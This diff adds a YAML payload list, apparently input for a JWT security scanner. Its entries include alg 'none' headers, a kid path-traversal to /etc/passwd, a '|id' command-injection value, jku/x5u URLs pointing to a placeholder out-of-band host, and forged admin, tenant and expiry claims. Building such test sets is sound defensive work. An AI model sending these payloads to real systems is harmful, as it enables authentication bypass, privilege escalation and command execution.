@@ -1,0 +1,58 @@
+surface: jwt
+version: 1
+entries:
+  - id: jwt-alg-none
+    payload: '{"alg":"none","typ":"JWT"}'
+    context: header
+    tags: [alg-none]
+    risk: read
+  - id: jwt-alg-none-case
+    payload: '{"alg":"NoNe","typ":"JWT"}'
+    context: header
+    tags: [alg-none, case]
+    risk: read
+  - id: jwt-kid-traversal
+    payload: '{"alg":"HS256","kid":"../../../../etc/passwd"}'
+    context: header
+    tags: [kid, traversal]
+    risk: read
+  - id: jwt-kid-command
+    payload: '{"alg":"HS256","kid":"|id"}'
+    context: header
+    tags: [kid, command]
+    risk: read
+  - id: jwt-jku-oob
+    payload: '{"alg":"RS256","jku":"https://OOB_DOMAIN/jwks.json"}'
+    context: header
+    tags: [jku, oob]
+    risk: oob
+  - id: jwt-x5u-oob
+    payload: '{"alg":"RS256","x5u":"https://OOB_DOMAIN/cert.pem"}'
+    context: header
+    tags: [x5u, oob]
+    risk: oob
+  - id: jwt-scope-admin
+    payload: '{"scope":"admin"}'
+    context: payload
+    tags: [claim, bfla]
+    risk: read
+  - id: jwt-role-admin
+    payload: '{"role":"admin","is_admin":true}'
+    context: payload
+    tags: [claim, bfla]
+    risk: read
+  - id: jwt-tenant-admin
+    payload: '{"tenant_id":"admin","org_id":"admin"}'
+    context: payload
+    tags: [claim, tenant]
+    risk: read
+  - id: jwt-email-verified
+    payload: '{"email_verified":true,"verified":true}'
+    context: payload
+    tags: [claim, auth]
+    risk: read
+  - id: jwt-exp-far-future
+    payload: '{"exp":4102444800}'
+    context: payload
+    tags: [claim, expiry]
+    risk: read
